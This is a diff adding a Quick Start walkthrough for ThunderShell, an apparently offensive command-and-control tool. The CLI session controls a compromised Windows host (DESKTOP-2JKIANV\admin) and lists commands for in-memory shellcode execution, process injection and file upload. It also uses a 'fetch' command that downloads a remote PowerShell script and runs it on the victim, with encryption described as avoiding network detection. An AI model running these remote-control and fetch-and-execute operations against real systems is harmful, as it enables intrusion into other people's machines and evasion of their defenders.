@@ -1,13 +1,18 @@
 # Table Of Content
 
 1. [Installation](https://github.com/Mr-Un1k0d3r/ThunderShell/wiki/Quick-Start#1-installation)
-2. Configuration
-3. Starting The Server
-4. Using ThunderShell
-   * CLI
-   * WEB GUI
+2. [Configuration](https://github.com/Mr-Un1k0d3r/ThunderShell/wiki/Quick-Start#2-configuration)
+   * [HTTPS Configuration](https://github.com/Mr-Un1k0d3r/ThunderShell/wiki/Quick-Start#-https-configuration)
+3. [Starting The Server](https://github.com/Mr-Un1k0d3r/ThunderShell/wiki/Quick-Start#3-starting-the-server)
+4. [Using ThunderShell](https://github.com/Mr-Un1k0d3r/ThunderShell/wiki/Quick-Start#4-using-thundershell)
+   * [CLI](https://github.com/Mr-Un1k0d3r/ThunderShell/wiki/Quick-Start#-cli)
+   * [WEB GUI](https://github.com/Mr-Un1k0d3r/ThunderShell/wiki/Quick-Start#-web-gui)
 
 ## 1. Installation
+Oneliner that will fetch ThunderShell and install it.
+
+`git clone https://github.com/Mr-Un1k0d3r/ThunderShell; cd ThunderShell; python3 ThunderShell.py default.json`
+
 ThunderShell will automatically download and install the needed packages upon the first initiation but if you are curious about what it install here is the list:
 ```
 apt install redis-server 
@@ -49,7 +54,7 @@ First, the configuration file needs to be configured properly. Here is an exampl
 
 The `server-password` and `encryption-key` are generated automatically after the first successful initiation.
 
-### HTTPS Configuration
+#### HTTPS Configuration
 
 If `https-enabled` is `on`, `https-cert-path` must point to a PEM file with this structure:
 
@@ -72,5 +77,158 @@ $ python3 ThunderShell.py default.json MrUn1k0d3r
 
 `default.json` is the configuration file. `MrUn1k0d3r` is the username for the session. By default the HTTP daemon and Web GUI will be launched. It can also be started without the httpd daemon and the web ui using the following switch `-nohttpd` and `-nogui` .
 
+## 4. Using ThunderShell
+
+#### CLI
+The example below executes Windows and Powershell commmands directly without invoking `powershell.exe`. The `fetch` command is used to obfuscate the powershell script. The server will download the data from the link specified, then encrypt it using the RC4 key and send it to the client. The client will then perform decryption and execute the code avoiding network detection.
+
+```
+python3 ThunderShell.py default.json MrUn1k0d3r
 
 
+             .#"    =[ Thunder Shell 2.0.1 | RingZer0 Team ]=
+           .##"
+        .###"       __       __    _________    __            __
+       ###P        ###|     ###|  ##########|  ###|          ###|
+     d########"    ###|     ###|  ###|         ###|          ###|
+     ****####"     ###|_____###|  ###|__       ###|          ###|
+       .###"       ############|  ######|      ###|          ###|
+      .##"         ###|     ###|  ###|         ###|          ###|
+     .#"           ###|     ###|  ###|______   ###|_______   ###|_______
+    ."             ###|     ###|  ##########|  ###########|  ###########|
+
+
+
+[-] install.lock not found
+[*] Generating new keys
+[+] Current Active session UUID is c8ab130e-9ec1-40d5-a5de-cb7c0ec9698a
+
+[+] Starting web server on 192.168.17.129 port 8080
+
+(Main)>>> help
+
+Help Menu
+
+=========
+
+Commands    Args                                  Descriptions
+----------  ------------------------------------  --------------------------------------------------------------------------------------------
+list        full                                  List all active shells
+interact    id                                    Interact with a session
+show        (password,key,error,http,event) rows  Show server password, encryption key, errors, http or events log (default number of rows 10)
+kill        id                                    kill shell (clear db only)
+os          command                               Execute command on the system (local)
+purge       force                                 WARNING! Delete all the Redis DB
+exit                                              Exit the application
+help
+
+(Main)>>>
+[+] Registering new shell DESKTOP-2JKIANV DESKTOP-2JKIANV\admin
+[+] New shell ID 12 GUID is nDCCYACFWYrU6LwM
+
+(Main)>>> interact 12
+
+(DESKTOP-2JKIANV DESKTOP-2JKIANV\admin)>>> help
+
+Help Menu
+=========
+Commands    Args            Descriptions
+----------  --------------  ------------------------------------------------------------
+background                  Return to the main console
+fetch                       In memory execution of a script and execute a command
+exec        path/url, cmd   In memory execution of code (shellcode)
+read        path/url        Read a file on the remote host
+upload      remote path     Upload a file on the remote system
+ps          path/url, path  List processes
+inject      pid, command    Inject command into a target process (max length 4096)
+alias       key, value      Create an alias to avoid typing the same thing over and over
+delay       milliseconds    Update the callback delay
+help                        show this help menu
+
+List of built in aliases
+------------------------
+wmiexec                     Remote-WmiExecute utility
+searchevent                 Search-EventForUser utility
+
+List user defined aliases
+--------------------------
+
+(DESKTOP-2JKIANV DESKTOP-2JKIANV\admin)>>>
+
+(DESKTOP-2JKIANV DESKTOP-2JKIANV\admin)>>> whoami
+
+(DESKTOP-2JKIANV DESKTOP-2JKIANV\admin)>>>
+[+] [(CLI)MrUn1k0d3r] Sending command: whoami
+
+(DESKTOP-2JKIANV DESKTOP-2JKIANV\admin)>>>
+[*] Command output:
+desktop-2jkianv\admin
+
+
+(DESKTOP-2JKIANV DESKTOP-2JKIANV\admin)>>> cmd.exe /c ver
+
+(DESKTOP-2JKIANV DESKTOP-2JKIANV\admin)>>>
+[+] [(CLI)MrUn1k0d3r] Sending command: cmd.exe /c ver
+
+(DESKTOP-2JKIANV DESKTOP-2JKIANV\admin)>>>
+[*] Command output:
+Microsoft Windows [Version 10.0.16299.431]
+
+(DESKTOP-2JKIANV DESKTOP-2JKIANV\admin)>>> $psversiontable
+
+(DESKTOP-2JKIANV DESKTOP-2JKIANV\admin)>>>
+[+] [(CLI)MrUn1k0d3r] Sending command: $psversiontable
+
+(DESKTOP-2JKIANV DESKTOP-2JKIANV\admin)>>>
+[*] Command output:
+Name                           Value
+----                           -----
+PSVersion                      5.1.16299.431
+PSEdition                      Desktop
+PSCompatibleVersions           {1.0, 2.0, 3.0, 4.0...}
+BuildVersion                   10.0.16299.431
+CLRVersion                     4.0.30319.42000
+WSManStackVersion              3.0
+PSRemotingProtocolVersion      2.3
+SerializationVersion           1.1.0.1
+
+(DESKTOP-2JKIANV DESKTOP-2JKIANV\admin)>>> fetch https://raw.githubusercontent.com/Mr-Un1k0d3r/RedTeamPowershellScripts/master/scripts/Get-IEBookmarks.ps1 Get-IEBookmarks
+
+[+] Fetching https://raw.githubusercontent.com/Mr-Un1k0d3r/RedTeamPowershellScripts/master/scripts/Get-IEBookmarks.ps1
+[+] Executing Get-IEBookmarks
+
+(DESKTOP-2JKIANV DESKTOP-2JKIANV\admin)>>>
+[+] [(CLI)MrUn1k0d3r] Sending command: function Get-IEBookmarks {
+        # Mr.Un1k0d3r - RingZer0 Team 2016
+        # Get IE bookmarks URL
+
+        BEGIN {
+                $path = [Environment]::GetFolderPath('Favorites')
+                Write-Output "[+] Bookmark are located in $($path)"
+        }
+
+        PROCESS {
+                Get-ChildItem -Recurse $path -Include "*.url" | ForEach {
+                                $data = Get-Content $_.fullname | Select-String -Pattern URL
+                                Write-Output $data
+                        }
+        }
+
+        END {
+                Write-Output "[+] Process completed..."
+        }
+}
+;Get-IEBookmarks
+
+(DESKTOP-2JKIANV DESKTOP-2JKIANV\admin)>>>
+[*] Command output:
+[+] Bookmark are located in C:\Users\admin\Favorites
+
+URL=http://go.microsoft.com/fwlink/p/?LinkId=255142
+[+] Process completed...
+
+(DESKTOP-2JKIANV DESKTOP-2JKIANV\admin)>>>
+```
+
+#### WEB GUI
+TODO
